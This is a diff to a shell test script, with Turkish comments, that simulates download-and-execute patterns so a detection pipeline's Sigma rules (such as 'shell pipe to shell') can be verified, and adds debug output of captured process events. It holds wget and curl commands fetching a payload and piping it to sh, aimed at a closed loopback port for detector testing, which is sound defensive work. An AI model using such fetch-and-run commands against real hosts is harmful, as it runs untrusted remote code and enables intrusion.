@@ -25,6 +25,7 @@ require curl
 require wget
 require chmod
 require sh
+require bash
 
 CURL_BIN=$(command -v curl)
 WGET_BIN=$(command -v wget)
@@ -41,7 +42,10 @@ sh -c "$CURL_BIN --connect-timeout 1 --max-time 1 -fsS http://127.0.0.1:9/payloa
 	>/dev/null 2>&1 || true
 
 echo "[3/3] wget /tmp + pipe-to-shell deseni (loopback kapalı port)"
-sh -c "$WGET_BIN -q -T 1 -O $WORKDIR/wget-payload http://127.0.0.1:9/payload | sh" \
+# Dash son komutta kendi PID'sini sleep'e dönüştürebildiği için dış kabuk
+# event'i kararsızlaşır. Bash pipeline'ı arka planda çalıştırırken built-in
+# wait ile kendi PID'sinde kalır; eşzamanlı sleep yalnız güvenli yaşam payıdır.
+bash -c "$WGET_BIN -q -T 1 -O $WORKDIR/wget-payload http://127.0.0.1:9/payload | sh & sleep 2 & wait" \
 	>/dev/null 2>&1 || true
 
 # Collector → detector → SQLite hattına kısa bir işleme payı ver.
@@ -73,6 +77,19 @@ check_rule "shell pipe to shell" "880973f3-9708-491c-a77b-2a35a1921158"
 
 if [ "$FAILED" -ne 0 ]; then
 	echo "Bazı sinyaller görülmedi; collector cmdline yakalama ve Sigma field mapping incelenmeli." >&2
+	echo "İlgili process_exec kayıtları:" >&2
+	if PROCESSES=$(curl -fsS "$API_BASE/api/events?type=process_exec&since=$SINCE&limit=500"); then
+		if command -v jq >/dev/null 2>&1; then
+			printf '%s' "$PROCESSES" | jq -r '
+				.[]
+				| select((.message // "") | test("embra-sim|wget|curl|chmod|sh -c|sleep"))
+				| "  time=\(.time) pid=\(.pid // 0) binary=\(.binary // "-") message=\(.message // "-")"' >&2
+		else
+			echo "  jq yok; ham kayıt için: $API_BASE/api/events?type=process_exec&since=$SINCE&limit=500" >&2
+		fi
+	else
+		echo "  process_exec kayıtları API'den okunamadı" >&2
+	fi
 	exit 1
 fi
 
